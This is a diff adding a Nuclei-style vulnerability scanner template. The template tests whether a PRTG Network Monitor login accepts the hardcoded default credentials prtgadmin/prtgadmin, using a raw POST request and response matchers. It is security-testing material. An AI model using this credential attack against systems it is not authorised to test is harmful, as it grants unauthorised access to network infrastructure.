@@ -1,0 +1,44 @@
+id: prtg-default-login
+name: PRTG Network Monitor - Hardcoded Credentials
+author: johnk3r
+severity: high
+description: PRTG Network Monitor contains a hardcoded credential vulnerability. An attacker can obtain access to user accounts and access sensitive information, modify data, and/or execute unauthorized operations.
+tags:
+- prtg
+- default-login
+- vuln
+- nuclei
+references:
+- https://www.paessler.com/manuals/prtg/login
+info:
+  cwe-id: CWE-798
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /public/checklogin.htm HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    loginurl=&username={{username}}&password={{password}}'
+  attack: pitchfork
+  payloads:
+    username:
+    - prtgadmin
+    password:
+    - prtgadmin
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    part: header
+    words:
+    - OCTOPUS
+    - /home
+    case-insensitive: true
+  - type: status
+    status:
+    - 302
